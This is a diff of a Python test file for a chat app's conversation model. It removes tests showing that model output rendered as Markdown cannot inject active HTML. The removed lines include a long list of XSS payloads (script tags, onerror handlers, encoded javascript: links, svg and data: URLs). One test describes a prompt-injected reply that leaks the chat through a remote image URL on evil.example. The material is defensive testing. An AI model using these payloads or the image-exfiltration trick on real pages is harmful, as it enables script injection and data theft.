@@ -1,25 +1,17 @@
-"""The Chat tab's conversation model and its Markdown rendering.
+"""The Chat tab's conversation model.
 
 Pure Python (no NiceGUI, no GPU, no model): the block operations, what a
-request sends, the "Copy all" transcript, and -- load-bearing -- that untrusted
-model output can never inject HTML or script into the page.
+request sends, the "Copy all" transcript. How the text is drawn, and that nothing
+in it can run, is ThemeForge's part ``markdown`` and tested there.
 """
 
 from __future__ import annotations
-
-import random
-import re
-import time
-from html.parser import HTMLParser
 
 import pytest
 
 from studioforge.gui.chat_conversation import (
     ChatMessage,
     Conversation,
-    close_open_fence,
-    plain_text,
-    render_markdown,
 )
 
 IMG = "data:image/png;base64,AAAA"
@@ -258,157 +250,17 @@ def test_as_markdown() -> None:
     assert Conversation().as_markdown() == ""
 
 
-# -- render_markdown: safety --------------------------------------------------
+# -- what the page draws -------------------------------------------------------
 
 
-@pytest.mark.parametrize(
-    ("source", "forbidden"),
-    [
-        ("<script>alert(1)</script>", "<script"),
-        ("<img src=x onerror=alert(1)>", "<img"),
-        ("[x](javascript:alert(1))", "javascript:"),
-        ("[x](JaVaScRiPt:alert(1))", "avascript"),
-        ("[d](data:text/html,<b>x</b>)", "data:"),
-        ("![pic](javascript:alert(1))", "javascript:"),
-        ('<a href="javascript:alert(1)">x</a>', "<a "),
-        ("<iframe src=https://evil></iframe>", "<iframe"),
-        ('[t](https://a.com "x\\" onmouseover=\\"alert(1)")', 'onmouseover="'),
-    ],
-)
-def test_render_markdown_never_emits_active_html(source: str, forbidden: str) -> None:
-    out = render_markdown(source)
-    assert forbidden not in out.lower()
-
-
-def test_render_markdown_escapes_raw_html() -> None:
-    out = render_markdown("raw <b>bold</b> & <script>x</script>")
-    assert "&lt;b&gt;bold&lt;/b&gt;" in out
-    assert "&lt;script&gt;" in out
-    assert "<b>" not in out
-
-
-def test_render_markdown_unsafe_link_keeps_text() -> None:
-    out = render_markdown("see [here](javascript:alert(1)) now")
-    assert "here" in out and "<a" not in out
-
-
-def test_render_markdown_safe_links_open_in_new_tab() -> None:
-    out = render_markdown("[site](https://example.com/?a=1&b=2) and [mail](mailto:a@b.c)")
-    assert 'href="https://example.com/?a=1&amp;b=2"' in out
-    assert 'href="mailto:a@b.c"' in out
-    assert out.count('target="_blank"') == 2
-    assert out.count('rel="noopener noreferrer nofollow"') == 2
-
-
-def test_render_markdown_never_loads_a_remote_image() -> None:
-    # A prompt-injected reply could smuggle the conversation out through the
-    # URL of an image the browser fetches by itself, so no <img> ever renders.
-    leak = "![cat](https://evil.example/cat.png?q=the+secret+plan)"
-    out = render_markdown(leak)
-    assert "<img" not in out and "src=" not in out
-    assert out == "<p>[image: cat] (https://evil.example/cat.png?q=the+secret+plan)</p>"
-    assert (
-        render_markdown("![](http://e.example/x.png)") == "<p>[image] (http://e.example/x.png)</p>"
-    )
-    ref = render_markdown('![a "b" <c>][1]\n\n[1]: https://e.example/i.png')
-    assert "<img" not in ref and "&lt;c&gt;" in ref
-    # Inside a link the link still works; the image inside it is still text.
-    linked = render_markdown("[![logo](https://e.example/l.png)](https://ok.example)")
-    assert '<a href="https://ok.example"' in linked and "<img" not in linked
-    assert render_markdown("![alt](javascript:alert(1))") == "<p>alt</p>"
-
-
-# -- render_markdown: formatting ----------------------------------------------
-
-
-def test_render_markdown_fenced_code_escapes_content() -> None:
-    out = render_markdown("```python\nprint('<hi>')\n```")
-    assert "<pre>" in out and "<code>" in out
-    assert "&lt;hi&gt;" in out and "<hi>" not in out
-
-
-def test_render_markdown_plain_fence() -> None:
-    out = render_markdown("```\nline1\nline2\n```")
-    assert out == "<pre><code>line1\nline2\n</code></pre>"
-
-
-def test_render_markdown_table() -> None:
-    out = render_markdown("| a | b |\n|:--|--:|\n| 1 | 2 |")
-    assert "<table>" in out and "<th" in out and "<td" in out
-    assert 'style="text-align:left;"' in out
-
-
-def test_render_markdown_unclosed_fence_mid_stream() -> None:
-    out = render_markdown("Here:\n```python\ndef f():\n    return 1")
-    assert "<pre>" in out and "```" not in out
-    assert "def" in out
-
-
-def test_close_open_fence() -> None:
-    assert close_open_fence("no code") == "no code"
-    assert close_open_fence("```\nx\n```") == "```\nx\n```"
-    assert close_open_fence("```py\nx") == "```py\nx\n```"
-    assert close_open_fence("````\nx\n```\n") == "````\nx\n```\n````"
-    # An info string never closes a block.
-    assert close_open_fence("```\nx\n```py\n").endswith("```py\n```")
-
-
-def test_render_markdown_single_newline_breaks() -> None:
-    assert "<br />" in render_markdown("line1\nline2")
-
-
-def test_render_markdown_snake_case_not_italic() -> None:
-    out = render_markdown("call my_long_function_name now")
-    assert "<em>" not in out and "my_long_function_name" in out
-    assert "<em>x</em>" in render_markdown("*x*")
-
-
-def test_render_markdown_lists_strike_and_blank() -> None:
-    out = render_markdown("Steps:\n- one\n- two\n\n~~old~~")
-    assert "<ul>" in out and "<li>one</li>" in out and "<s>old</s>" in out
-    assert render_markdown("") == ""
-
-
-def test_render_markdown_never_raises(monkeypatch: pytest.MonkeyPatch) -> None:
-    import studioforge.gui.chat_conversation as cc
-
-    def boom(*_args: object, **_kwargs: object) -> str:
-        raise RuntimeError("renderer bug")
-
-    monkeypatch.setattr(cc.markdown2, "markdown", boom)
-    assert cc.render_markdown("<b>x</b>") == "<pre>&lt;b&gt;x&lt;/b&gt;</pre>"
-
-
-# -- plain_text ---------------------------------------------------------------
-
-
-def test_plain_text_basics() -> None:
-    source = (
-        "# Title\n"
-        "Some **bold**, *italic*, ~~gone~~ and `snake_case` text.\n"
-        "* first\n"
-        "+ second\n"
-        "> quoted\n"
-        "See [docs](https://example.com) or <https://a.b>.\n"
-        "```python\n"
-        "x = **not_bold**\n"
-        "```"
-    )
-    assert plain_text(source) == (
-        "Title\n"
-        "Some bold, italic, gone and snake_case text.\n"
-        "- first\n"
-        "- second\n"
-        "quoted\n"
-        "See docs (https://example.com) or https://a.b.\n"
-        "x = **not_bold**"
-    )
-
-
-def test_plain_text_keeps_snake_case_and_tables() -> None:
-    assert plain_text("my_var_name stays") == "my_var_name stays"
-    assert plain_text("| a | b |\n|---|---|\n| 1 | 2 |") == "| a | b |\n| 1 | 2 |"
-    assert plain_text("") == ""
+def test_the_page_gets_what_the_engine_sent_until_somebody_edits_it() -> None:
+    convo = Conversation()
+    convo.add_user("hi")
+    reply = convo.add_assistant("m")
+    reply.raw, reply.content, reply.reasoning = "<think>hm</think>**Hi**", "**Hi**", "hm"
+    assert reply.drawn == ("<think>hm</think>**Hi**", "")
+    convo.edit(reply.id, "Hello")
+    assert reply.drawn == ("Hello", "hm")
 
 
 # -- review regressions -------------------------------------------------------
@@ -427,133 +279,3 @@ def test_regenerate_never_drops_a_real_answer_between_question_and_reply() -> No
     assert convo.regenerate_point(a2.id) is u1
     a1.failed, a1.content = False, "   "
     assert convo.can_regenerate(a2.id) is True
-
-
-class _Audit(HTMLParser):
-    """Parses render_markdown output the way a browser would see its tags."""
-
-    def __init__(self) -> None:
-        super().__init__(convert_charrefs=True)
-        self.problems: list[str] = []
-
-    def handle_starttag(self, tag: str, attrs: list[tuple[str, str | None]]) -> None:
-        if tag not in ALLOWED:
-            self.problems.append(f"tag {tag}")
-        for name, value in attrs:
-            value = value or ""
-            if name.startswith("on") or name not in ATTRS:
-                self.problems.append(f"attr {tag}.{name}")
-            if name == "href" and not re.match(r"(https?|mailto):", value, re.I):
-                self.problems.append(f"href {value!r}")
-            if name == "src" and not re.match(r"https?:", value, re.I):
-                self.problems.append(f"src {value!r}")
-            if name == "style" and not re.fullmatch(r"text-align:(left|right|center);?", value):
-                self.problems.append(f"style {value!r}")
-
-
-ALLOWED = {
-    "p", "br", "hr", "strong", "b", "em", "i", "s", "del", "code", "pre", "div", "span",
-    "ul", "ol", "li", "blockquote", "h1", "h2", "h3", "h4", "h5", "h6",
-    "table", "thead", "tbody", "tr", "th", "td", "a", "img",
-}  # fmt: skip
-ATTRS = {"href", "title", "target", "rel", "src", "alt", "loading", "referrerpolicy", "class",
-         "style"}  # fmt: skip
-
-ATTACKS = [
-    "[x](jav&#x61;script:alert(1))",
-    "[x](jav&#97;script:alert(1))",
-    "[x](&#106;avascript:alert(1))",
-    '<a href="jav&#x61;script:alert(1)">x</a>',
-    "[x](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)",
-    "![x](data:image/svg+xml,<svg onload=alert(1)>)",
-    "[x](vbscript:msgbox(1))",
-    "[x]( javascript:alert(1))",
-    "[x](java\tscript:alert(1))",
-    "[x](java\nscript:alert(1))",
-    "[x](\x01javascript:alert(1))",
-    "[x](<javascript:alert(1)>)",
-    "[x](//evil.example/x)",
-    "<svg onload=alert(1)>",
-    "<svg><script>alert(1)</script></svg>",
-    "<style>body{display:none}</style>",
-    "<math><mi xlink:href=javascript:alert(1)>x</mi></math>",
-    '[t](https://a.com "a\\" onmouseover=\\"x")',
-    "[t](https://a.com 'a\" onmouseover=\"x')",
-    '![a" onerror="alert(1)](https://a.com/x.png)',
-    "![a' onerror=alert(1) x='](https://a.com/x.png)",
-    "[r][1]\n\n[1]: javascript:alert(1)",
-    '[r][1]\n\n[1]: https://ok.com "t\\" onclick=\\"x"',
-    "![r][1]\n\n[1]: javascript:alert(1)",
-    "<javascript:alert(1)>",
-    '<http://a.com/"onmouseover="alert(1)>',
-    "&lt;script&gt;alert(1)&lt;/script&gt;",
-    "&#60;img src=x onerror=alert(1)&#62;",
-    "&#x3C;script&#x3E;alert(1)&#x3C;/script&#x3E;",
-    "```html\n<script>alert(1)</script>\n```",
-    "```python\n'</code></pre><img src=x onerror=alert(1)>'\n```",
-    '```x" onclick="alert(1)\nhi\n```',
-    "```\n<script>alert(1)</script>",  # unclosed fence plus HTML
-    "text\n```\n<img src=x onerror=alert(1)>\n",
-    "`</code><script>alert(1)</script>`",
-    "<b><i>nested</b></i><div><span>unclosed",
-    '<a href="https://x"><a href="javascript:1">y</a></a>',
-    "[a [b](javascript:1)](https://ok)",
-    "[![img](javascript:1)](https://ok)",
-    "[![img](https://ok/i.png)](javascript:1)",
-    "**<img src=x onerror=1>**\n__<x>__",
-    "<!-- --><script>x</script> <![CDATA[<script>]]> <?php x ?> <!doctype html>",
-    "| a |\n|---|\n| <script>alert(1)</script> |",
-    "| a |\n|:--|\n| [x](javascript:1) |",
-    '<div markdown="1">*x*</div>',
-    "x\n<details open ontoggle=alert(1)>",
-    "    <script>indented</script>",
-    "[x](https://ok.com/</a><script>alert(1)</script>)",
-    "line1\n<script>\nline2\n</script>",
-    "a_<script>_b *<img src=x onerror=1>*",
-]
-
-
-@pytest.mark.parametrize("source", ATTACKS, ids=[f"attack{i}" for i in range(len(ATTACKS))])
-def test_render_markdown_output_passes_a_browser_eye_audit(source: str) -> None:
-    out = render_markdown(source)
-    audit = _Audit()
-    audit.feed(out)
-    audit.close()
-    assert audit.problems == [], (source, out)
-
-
-def test_render_markdown_fuzz_never_emits_active_html() -> None:
-    rng = random.Random(20260929)
-    alphabet = list("<>\"'`&#;:=/()[]!*_~|-\n ") + ["javascript:", "onerror", "script", "a", "x"]
-    for _ in range(300):
-        source = "".join(rng.choice(alphabet) for _ in range(rng.randint(1, 120)))
-        out = render_markdown(source)
-        audit = _Audit()
-        audit.feed(out)
-        audit.close()
-        assert audit.problems == [], (source, out)
-
-
-@pytest.mark.parametrize(
-    "source",
-    ["\ud800 lone surrogate", "nul \x00 byte <b>", "\x1b[31mred", ">" * 3000 + " deep",
-     "".join("  " * i + "- x\n" for i in range(200)), "\r\n\r\n", "```", "````\n```"],
-    ids=["surrogate", "nul", "ansi", "deep-quote", "deep-list", "crlf", "fence", "fence4"],
-)  # fmt: skip
-def test_render_markdown_odd_input_returns_safe_html(source: str) -> None:
-    out = render_markdown(source)
-    assert isinstance(out, str)
-    assert "<b>" not in out and "<script" not in out
-
-
-def test_plain_text_is_not_quadratic_on_pathological_lines() -> None:
-    # Unbounded, these lines took minutes (the event loop is the gateway's).
-    for line in ("[a](" * 5000, "![" * 10000, "*a _b " * 4000, "~~a " * 5000):
-        started = time.perf_counter()
-        assert plain_text(line)
-        assert time.perf_counter() - started < 2.0, line[:12]
-
-
-def test_plain_text_links_with_titles_and_images() -> None:
-    source = '[docs](https://e.com/x "Title") and ![cat](https://e.com/c.png "t") ok'
-    assert plain_text(source) == "docs (https://e.com/x) and cat ok"
